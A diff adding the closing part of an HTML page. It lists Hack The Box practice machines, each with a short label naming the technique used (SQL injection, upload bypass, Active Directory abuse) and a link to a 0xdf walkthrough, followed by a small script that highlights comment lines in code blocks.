+<tr><td>Soccer</td><td>SQLi over WebSockets</td><td><a href="https://0xdf.gitlab.io/2023/06/10/htb-soccer.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Help</td><td>Authenticated SQLi + upload bypass</td><td><a href="https://0xdf.gitlab.io/2019/06/08/htb-help.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Phoenix</td><td>Time-based blind SQLi with sqlmap</td><td><a href="https://0xdf.gitlab.io/2022/06/25/htb-phoenix.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Intentions</td><td>SQLi + ImageMagick object injection → webshell</td><td><a href="https://0xdf.gitlab.io/2023/10/14/htb-intentions.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Altered</td><td>SQLi → webshell, privesc via Dirty Pipe</td><td><a href="https://0xdf.gitlab.io/2022/03/30/htb-altered.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Driver</td><td>File upload abuse → creds → PrintNightmare</td><td><a href="https://0xdf.gitlab.io/2022/02/26/htb-driver.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Analysis</td><td>Upload bypass → webshell/HTA → WinRM</td><td><a href="https://0xdf.gitlab.io/2024/06/01/htb-analysis.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>StreamIO</td><td>WinRM foothold → LAPS abuse</td><td><a href="https://0xdf.gitlab.io/2022/09/17/htb-streamio.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Mirage</td><td>NFS leak + DNS abuse + Kerberoasting chain</td><td><a href="https://0xdf.gitlab.io/2025/11/22/htb-mirage.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Pirate</td><td>AD gMSA password abuse → DC WinRM</td><td><a href="https://0xdf.gitlab.io/2026/09/05/htb-pirate.html" style="color:var(--link)">0xdf</a></td></tr>
+<tr><td>Certificate</td><td>AD CS (ESC) abuse chain</td><td><a href="https://0xdf.gitlab.io/2025/10/04/htb-certificate.html" style="color:var(--link)">0xdf</a></td></tr>
+</table>
+</section>
+
+</main>
+<script>
+document.querySelectorAll('pre').forEach(function(pre){
+ pre.innerHTML = pre.innerHTML.split('\n').map(function(line){
+   if(/^\s*#/.test(line)) return '<span class="cm">'+line+'</span>';
+   return line;
+ }).join('\n');
+});
+</script>
+</body>
+</html>
